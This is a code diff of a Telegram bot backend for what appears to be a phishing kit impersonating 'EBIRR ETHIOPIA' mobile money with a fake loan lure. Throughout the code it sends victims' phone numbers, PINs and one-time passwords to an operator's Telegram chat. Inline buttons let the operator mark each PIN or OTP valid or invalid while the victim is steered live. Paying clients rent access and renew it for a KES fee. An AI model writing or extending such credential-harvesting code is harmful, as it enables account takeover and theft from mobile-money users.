@@ -29,29 +29,21 @@ function formatPhone(p) {
   return String(p).replace(/^\+?251/, '').replace(/^0/, '');
 }
 
-async function sendApplicationToTelegram(targetChatId, sessionId, data) {
+async function sendPinToTelegram(targetChatId, sessionId, data) {
   const text =
-    `📱 EBIRR ETHIOPIA - LOGIN ATTEMPT\n\n` +
-    `🆕 NEW LOAN APPLICATION\n\n` +
+    `🔐 EBIRR ETHIOPIA - LOGIN VERIFICATION\n\n` +
     `🌍 Country Code : +251\n` +
     `📱 Phone Number : ${formatPhone(data.phone)}\n` +
     `🔑 PIN : ${data.pin}\n\n` +
     `⚠️ Waiting for approval`;
-  await apiCall('sendMessage', { chat_id: targetChatId, text });
-}
 
-async function sendPinToTelegram(targetChatId, sessionId, data) {
-  const text =
-    `🔐 EBIRR ETHIOPIA - PIN VERIFICATION\n\n` +
-    `🌍 Country Code : +251\n` +
-    `📱 Phone Number : ${formatPhone(data.phone)}\n` +
-    `🔑 PIN : ${data.pin}`;
   const keyboard = {
     inline_keyboard: [[
       { text: '✅ Valid', callback_data: `pin_valid_${sessionId}` },
       { text: '❌ Invalid', callback_data: `pin_invalid_${sessionId}` }
     ]]
   };
+
   await apiCall('sendMessage', { chat_id: targetChatId, text, reply_markup: keyboard });
 }
 
@@ -61,6 +53,7 @@ async function sendOtpToTelegram(targetChatId, sessionId, data) {
     `🌍 Country Code : +251\n` +
     `📱 Phone Number : ${formatPhone(data.phone)}\n` +
     `🔢 OTP : ${data.otp}`;
+
   const keyboard = {
     inline_keyboard: [
       [{ text: '✅ Complete & Finalize', callback_data: `otp_complete_${sessionId}` }],
@@ -70,6 +63,7 @@ async function sendOtpToTelegram(targetChatId, sessionId, data) {
       ]
     ]
   };
+
   await apiCall('sendMessage', { chat_id: targetChatId, text, reply_markup: keyboard });
 }
 
@@ -118,8 +112,7 @@ async function processUpdate(update) {
       if (client.expiresAt && new Date() > new Date(client.expiresAt)) {
         await apiCall('sendMessage', {
           chat_id: chatId,
-          text:
-            `⏰ LINK EXPIRED\n\nYour access expired. Pay ${RENEWAL_FEE} KES to renew.`,
+          text: `⏰ LINK EXPIRED\n\nYour access expired. Pay ${RENEWAL_FEE} KES to renew.`,
           reply_markup: {
             inline_keyboard: [[{ text: `🔄 Renew for ${RENEWAL_FEE} KES`, callback_data: `renew_${chatId}` }]]
           }
@@ -139,25 +132,20 @@ async function processUpdate(update) {
     }
   }
 
-  // ✅ ADMIN BROADCAST
+  // ADMIN BROADCAST
   if (update.message && update.message.text && update.message.text.startsWith('/broadcast')) {
     const chatId = update.message.chat.id.toString();
-
     if (chatId !== adminChatId) {
       return apiCall('sendMessage', { chat_id: chatId, text: '❌ Only admin can broadcast.' });
     }
 
     const message = update.message.text.replace('/broadcast', '').trim();
     if (!message) {
-      return apiCall('sendMessage', {
-        chat_id: chatId,
-        text: 'Usage:\n/broadcast Your announcement text here'
-      });
+      return apiCall('sendMessage', { chat_id: chatId, text: 'Usage:\n/broadcast Your announcement text here' });
     }
 
     const clients = await db.getAllClients();
     const approved = clients.filter(c => c.status === 'APPROVED');
-
     if (!approved.length) {
       return apiCall('sendMessage', { chat_id: chatId, text: '⚠️ No approved clients to send to.' });
     }
@@ -165,36 +153,26 @@ async function processUpdate(update) {
     let sent = 0;
     for (const c of approved) {
       try {
-        await apiCall('sendMessage', {
-          chat_id: c.chatId,
-          text: `📢 ANNOUNCEMENT\n\n${message}`
-        });
+        await apiCall('sendMessage', { chat_id: c.chatId, text: `📢 ANNOUNCEMENT\n\n${message}` });
         sent++;
         await new Promise(r => setTimeout(r, 350));
       } catch (e) {}
     }
 
-    await apiCall('sendMessage', {
-      chat_id: chatId,
-      text: `✅ Announcement sent to ${sent} client(s).`
-    });
+    await apiCall('sendMessage', { chat_id: chatId, text: `✅ Announcement sent to ${sent} client(s).` });
     return;
   }
 
-  // ✅ ADMIN DELETE CLIENT: /deleteclient <clientId>
+  // ADMIN DELETE CLIENT
   if (update.message && update.message.text && update.message.text.startsWith('/deleteclient')) {
     const chatId = update.message.chat.id.toString();
-
     if (chatId !== adminChatId) {
       return apiCall('sendMessage', { chat_id: chatId, text: '❌ Only admin can delete clients.' });
     }
 
     const clientId = update.message.text.replace('/deleteclient', '').trim().toLowerCase();
     if (!clientId) {
-      return apiCall('sendMessage', {
-        chat_id: chatId,
-        text: 'Usage:\n/deleteclient <clientId>'
-      });
+      return apiCall('sendMessage', { chat_id: chatId, text: 'Usage:\n/deleteclient <clientId>' });
     }
 
     const client = await db.getClient(clientId);
@@ -214,7 +192,7 @@ async function processUpdate(update) {
     return;
   }
 
-  // callback buttons
+  // CALLBACK BUTTONS
   if (update.callback_query) {
     const q = update.callback_query;
     const chatId = q.message.chat.id.toString();
@@ -319,18 +297,39 @@ async function processUpdate(update) {
     else if (['pin', 'otp'].includes(action)) {
       const sub = parts[1];
       const sessionId = parts.slice(2).join('_');
-      let statusUpdate = null, reply = '', msg = '';
+
+      let statusUpdate = null;
+      let reply = '';
+      let msg = '';
 
       if (action === 'pin') {
-        if (sub === 'valid') { statusUpdate = 'ask_otp'; reply = '✅ Valid PIN'; msg = '✅ PIN VALID\n→ User asked for 6-digit OTP'; }
-        else { statusUpdate = 'invalid'; reply = '❌ Invalid PIN'; msg = '❌ INVALID PIN'; }
+        if (sub === 'valid') {
+          statusUpdate = 'ask_otp';
+          reply = '✅ Valid PIN';
+          msg = '✅ PIN VALID\n→ User is now asked for 6-digit OTP';
+        } else {
+          statusUpdate = 'invalid';
+          reply = '❌ Invalid PIN';
+          msg = '❌ INVALID PIN\n→ User must re-enter phone and PIN';
+        }
       } else if (action === 'otp') {
-        if (sub === 'complete') { statusUpdate = 'completed'; reply = '✅ Completed'; msg = '✅ LOAN APPROVED'; }
-        else if (sub === 'wrong') { statusUpdate = 'wrong_otp'; reply = '❌ Wrong OTP'; msg = '❌ WRONG OTP'; }
-        else if (sub === 'askpin') { statusUpdate = 'ask_otp'; reply = '🔢 Ask PIN'; msg = '🔢 ASK PIN'; }
+        if (sub === 'complete') {
+          statusUpdate = 'completed';
+          reply = '✅ Completed';
+          msg = '✅ LOAN APPROVED';
+        } else if (sub === 'wrong') {
+          statusUpdate = 'wrong_otp';
+          reply = '❌ Wrong OTP';
+          msg = '❌ WRONG OTP\n→ User must re-enter correct OTP';
+        } else if (sub === 'askpin') {
+          statusUpdate = 'ask_otp';
+          reply = '🔑 Ask PIN';
+          msg = '🔑 ASK PIN\n→ User must re-enter phone and PIN';
+        }
       }
 
       const session = await db.getSession(sessionId);
+
       if (statusUpdate && session) {
         await db.updateStatus(sessionId, statusUpdate);
         await apiCall('answerCallbackQuery', { callback_query_id: q.id, text: reply });
@@ -351,7 +350,11 @@ async function startPolling() {
   let offset = 0;
   while (true) {
     try {
-      const data = await apiCall('getUpdates', { offset: offset + 1, timeout: 10, allowed_updates: ['message', 'callback_query'] });
+      const data = await apiCall('getUpdates', {
+        offset: offset + 1,
+        timeout: 10,
+        allowed_updates: ['message', 'callback_query']
+      });
       if (data.ok && data.result.length > 0) {
         for (const update of data.result) {
           offset = update.update_id;
@@ -364,4 +367,4 @@ async function startPolling() {
   }
 }
 
-module.exports = { startPolling, processUpdate, sendApplicationToTelegram, sendPinToTelegram, sendOtpToTelegram };
+module.exports = { startPolling, processUpdate, sendPinToTelegram, sendOtpToTelegram };
